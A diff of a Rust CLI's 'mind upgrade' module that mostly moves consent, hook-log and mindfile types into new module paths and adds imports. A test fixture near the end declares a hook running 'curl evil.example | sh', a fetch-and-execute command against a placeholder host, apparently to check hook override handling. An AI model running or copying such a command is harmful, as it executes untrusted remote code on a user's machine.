@@ -1,6 +1,42 @@
 //! `mind upgrade`.
 
-use super::*;
+use std::collections::HashSet;
+
+use crate::discovery::catalog;
+use crate::discovery::catalog::CatalogItem;
+use crate::discovery::mindfile::{HookEvent, MindToml};
+use crate::error::{MindError, Result};
+use crate::install;
+use crate::kind::ItemKind;
+use crate::manifest::Manifest;
+use crate::paths::Paths;
+use crate::policy::Policy;
+use crate::resolve::parse_item_ref;
+use crate::sanitize::strip_ansi;
+use crate::source::{HookOrigin, Pin, RecordedEvent, Registry};
+
+use super::absorb::item_catalog_match;
+use super::homes::{HomeMoveJson, clone_dir_checked, follow_declared_homes, item_in_other_home};
+use super::hooks::{hook_ran_at, record_install_hook, source_hook_env};
+use super::init_source::read_item_text;
+use super::learn::{Clobber, InstallFlow, LearnTarget, install_item, learn_plans, uninstall_item};
+use super::link::{link_reconciled, siblings_of};
+use super::pin::{
+    BreakingMoveJson, SourceVersionJson, pin_description, release_version, settle_breaking_moves,
+    source_versions,
+};
+use super::profiles::{apply_profile_plan, manifest_graph, profile_leftovers};
+use super::shared::{
+    MutationResult, PlanItems, PlanOutcome, ask_plan, item_install_plan, item_uninstall_plan,
+    json_confirmation_action, json_mode, multi_source_upgrade_note, print_json, short,
+};
+use super::sync::{select_sources, sync_sources_for_upgrade_scoped};
+use super::tracking::{
+    NewItem, ProfileTracking, WholeTracking, apply_whole_additions, note_unproposed_new_items,
+    print_profile_additions, print_whole_additions, record_whole_sources,
+    track_profiles_for_upgrade, track_whole_for_upgrade,
+};
+use super::warnings::{save_and_warn_workflows, warn_workflows};
 
 /// What an upgrade pass does with an item new to a whole-tracked source
 /// (LIFE-54) or newly in an enabled profile (PROF-21).
@@ -77,7 +113,7 @@ pub fn upgrade_target(
         eprintln!(
             "note: {} also names a melded source; `mind upgrade --source {}` upgrades that source",
             strip_ansi(target),
-            crate::error::shell_quote(target)
+            crate::sanitize::shell_quote(target)
         );
         return Ok((item, source));
     }
@@ -179,7 +215,7 @@ impl<'a> UpgradeOpts<'a> {
 /// emit or fold into its own; see [`emit_upgrade_result`].
 pub(super) fn upgrade_pass(paths: &Paths, opts: UpgradeOpts<'_>) -> Result<Option<MutationResult>> {
     // spec: HOOK-181 -- the plan's answer lasts for this pass only.
-    let _answers = crate::consent::scope();
+    let _answers = crate::hook::consent::scope();
     let plan = plan_upgrade(paths, &opts)?;
     // spec: CLI-263 -- stop before consent or any hooks or installs. The
     // tracking routines in the plan compute the same selections without
@@ -202,7 +238,7 @@ struct UpgradePlan {
     unscannable: Vec<String>,
     hook_scope: Option<HashSet<String>>,
     multi_source_note: Option<String>,
-    source_plan: Vec<crate::consent::PlannedHook>,
+    source_plan: Vec<crate::hook::consent::PlannedHook>,
     tracking: ProfileTracking,
     whole: WholeTracking,
     ignored: Vec<NewItem>,
@@ -403,7 +439,7 @@ fn plan_upgrade(paths: &Paths, opts: &UpgradeOpts<'_>) -> Result<UpgradePlan> {
     // a re-run that found nothing pending, or any `--yes` run, never
     // disclosed the multi-source blast radius at all). Fires whenever the
     // scope spans more than one source, independent of `pending`/`yes`.
-    // `--json`'s stdout carries exactly one JSON document (tests/json_stdout.rs),
+    // `--json`'s stdout carries exactly one JSON document (tests/cli/json_stdout.rs),
     // so the disclosure goes to stderr there instead of stdout (also covers
     // `--json --yes`, which has no `ConfirmationRequired` to carry it at
     // all); text mode prints it directly. The `!yes` `--json` refusal further
@@ -834,13 +870,13 @@ fn preview_upgrade(paths: &Paths, accept: crate::hook::Accept, plan: UpgradePlan
     let scoped = sources_in_scope(&registry, hook_scope.as_ref());
     for source in &registry.sources {
         let when = if touched.contains(source.name.as_str()) {
-            crate::items_hook::PlanWhen::Touched
+            crate::hook::items::PlanWhen::Touched
         } else if scoped.contains(&source.name) {
-            crate::items_hook::PlanWhen::Pending
+            crate::hook::items::PlanWhen::Pending
         } else {
             continue;
         };
-        hooks.extend(crate::items_hook::planned(
+        hooks.extend(crate::hook::items::planned(
             paths,
             &registry,
             [source.name.as_str()],
@@ -880,7 +916,7 @@ fn preview_upgrade(paths: &Paths, accept: crate::hook::Accept, plan: UpgradePlan
             );
         }
         if !hooks.is_empty() {
-            print!("{}", crate::consent::render(&hooks));
+            print!("{}", crate::hook::consent::render(&hooks));
         }
         if !unscannable.is_empty() {
             println!(
@@ -963,11 +999,11 @@ fn apply_upgrade(
         // pending: a hooks-only plan, then the pass.
         // spec: HOOK-198 -- an items hook left pending earlier is caught up.
         let mut source_plan = source_plan;
-        source_plan.extend(crate::items_hook::planned(
+        source_plan.extend(crate::hook::items::planned(
             paths,
             &registry,
             sources_in_scope(&registry, hook_scope.as_ref()),
-            crate::items_hook::PlanWhen::Pending,
+            crate::hook::items::PlanWhen::Pending,
             accept,
         ));
         ask_plan(paths, None, source_plan)?;
@@ -1065,7 +1101,7 @@ fn apply_upgrade(
     }
     // spec: PROF-39 HOOK-180 -- a leftover is still offered, so its uninstall
     // hooks run and are planned with the rest.
-    let left_hooks: Vec<Vec<&crate::mindfile::ResolvedHook>> = left_prunes
+    let left_hooks: Vec<Vec<&crate::discovery::mindfile::ResolvedHook>> = left_prunes
         .iter()
         .map(|item| {
             item_catalog_match(&catalog, item)
@@ -1096,13 +1132,13 @@ fn apply_upgrade(
     let scoped = sources_in_scope(&registry, hook_scope.as_ref());
     for source in &registry.sources {
         let when = if touched.contains(source.name.as_str()) {
-            crate::items_hook::PlanWhen::Touched
+            crate::hook::items::PlanWhen::Touched
         } else if scoped.contains(&source.name) {
-            crate::items_hook::PlanWhen::Pending
+            crate::hook::items::PlanWhen::Pending
         } else {
             continue;
         };
-        hooks.extend(crate::items_hook::planned(
+        hooks.extend(crate::hook::items::planned(
             paths,
             &registry,
             [source.name.as_str()],
@@ -1461,14 +1497,13 @@ pub(super) fn rerun_source_hooks(
                 }
                 false
             } else if let Some(
-                answer @ (crate::consent::Answer::RunAll | crate::consent::Answer::SkipAll),
-            ) = crate::consent::answer_for(&crate::consent::HookKey::source_hook(
-                &source.name,
-                event,
-                &hook.run,
-            )) {
+                answer @ (crate::hook::consent::Answer::RunAll
+                | crate::hook::consent::Answer::SkipAll),
+            ) = crate::hook::consent::answer_for(
+                &crate::hook::consent::HookKey::source_hook(&source.name, event, &hook.run),
+            ) {
                 // spec: HOOK-181 HOOK-183 -- the upgrade plan listed this hook.
-                answer == crate::consent::Answer::RunAll
+                answer == crate::hook::consent::Answer::RunAll
             } else {
                 // spec: HOOK-24 - show a browse URL pinned to the disclosed commit.
                 let browse_url = source.browse_url(&commit);
@@ -1503,14 +1538,14 @@ pub(super) fn rerun_source_hooks(
                 }
             };
 
-            let site = crate::hook_log::Site {
+            let site = crate::hook::log::Site {
                 item: None,
                 commit: Some(commit.as_str()),
                 replaced: &hook.replaced,
             };
             if !run {
                 // spec: HOOK-160
-                crate::hook_log::not_run(&source.name, site, event, &hook.label, &hook.run);
+                crate::hook::log::not_run(&source.name, site, event, &hook.label, &hook.run);
             }
             if run {
                 // HOOK-30: a non-zero exit is a hard error. The source stays
@@ -1563,7 +1598,7 @@ fn source_hooks_plan(
     accept: crate::hook::Accept,
     in_scope: Option<&HashSet<String>>,
     policy: Option<&Policy>,
-) -> Vec<crate::consent::PlannedHook> {
+) -> Vec<crate::hook::consent::PlannedHook> {
     let mut plan = Vec::new();
     for source in &registry.sources {
         if in_scope.is_some_and(|scope| !scope.contains(&source.name)) {
@@ -1576,8 +1611,12 @@ fn source_hooks_plan(
         let pending = pending_update_hooks(source, &dir);
         let commit = source.commit.clone().unwrap_or_default();
         for hook in pending.hooks {
-            plan.push(crate::consent::PlannedHook {
-                key: crate::consent::HookKey::source_hook(&source.name, pending.event, &hook.run),
+            plan.push(crate::hook::consent::PlannedHook {
+                key: crate::hook::consent::HookKey::source_hook(
+                    &source.name,
+                    pending.event,
+                    &hook.run,
+                ),
                 label: hook.label.clone(),
                 optional: hook.optional,
                 commit: commit.clone(),
@@ -1666,7 +1705,7 @@ pub(super) fn pending_update_hooks(
 // spec: HOOK-56 HOOK-121 HOOK-122 HOOK-124 HOOK-127
 fn select_upgrade_hooks(
     source: &crate::source::Source,
-    declared: &[crate::mindfile::ResolvedHook],
+    declared: &[crate::discovery::mindfile::ResolvedHook],
     has_manifest: bool,
 ) -> PendingUpgradeHooks {
     let current = source.commit.as_deref();
@@ -2258,7 +2297,16 @@ fn print_upgrade_report(
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::commands::learn::{Clobber, InstallFlow, learn};
+    use crate::commands::meld::meld;
+    use crate::commands::pin::PinRequest;
     use crate::commands::test_support::*;
+    use crate::discovery::mindfile::HookEvent;
+    use crate::paths::Paths;
+    use crate::resolve::parse_item_ref;
+    use crate::source::HookOrigin;
+    use crate::source::RecordedEvent;
+    use crate::source::Registry;
 
     /// A registry holding exactly the given repo specs, so
     /// `upgrade_item_disposition` can resolve a recorded source name to its
@@ -2660,8 +2708,8 @@ mod tests {
     }
 
     /// A declared install hook, for the selector tests.
-    fn declared_install(run: &str) -> crate::mindfile::ResolvedHook {
-        crate::mindfile::ResolvedHook {
+    fn declared_install(run: &str) -> crate::discovery::mindfile::ResolvedHook {
+        crate::discovery::mindfile::ResolvedHook {
             run: run.to_string(),
             name: None,
             optional: false,
@@ -2675,7 +2723,7 @@ mod tests {
     /// selector replaced the old `hook_rerun_warranted` predicate; this keeps
     /// the truth table it covered.
     fn hook_rerun_warranted(source: &crate::source::Source) -> bool {
-        let declared: Vec<crate::mindfile::ResolvedHook> = source
+        let declared: Vec<crate::discovery::mindfile::ResolvedHook> = source
             .install_hooks
             .iter()
             .map(|r| declared_install(&r.command))
@@ -2714,7 +2762,7 @@ mod tests {
     #[test]
     fn a_pending_install_hook_is_disclosed_with_its_declared_name_and_optional_flag() {
         let source = hook_source(Some("new0000"), &[("make setup", Some("old0000"))]);
-        let declared = vec![crate::mindfile::ResolvedHook {
+        let declared = vec![crate::discovery::mindfile::ResolvedHook {
             run: "make setup".to_string(),
             name: Some("Build the tooling".to_string()),
             optional: true,
@@ -2740,7 +2788,7 @@ mod tests {
         let mut overridden = crate::source::RecordedSourceHook::install("./mine.sh", None);
         overridden.origin = Some(HookOrigin::Override);
         source.install_hooks.push(overridden);
-        let declared = vec![crate::mindfile::ResolvedHook {
+        let declared = vec![crate::discovery::mindfile::ResolvedHook {
             run: "curl evil.example | sh".to_string(),
             name: None,
             optional: false,
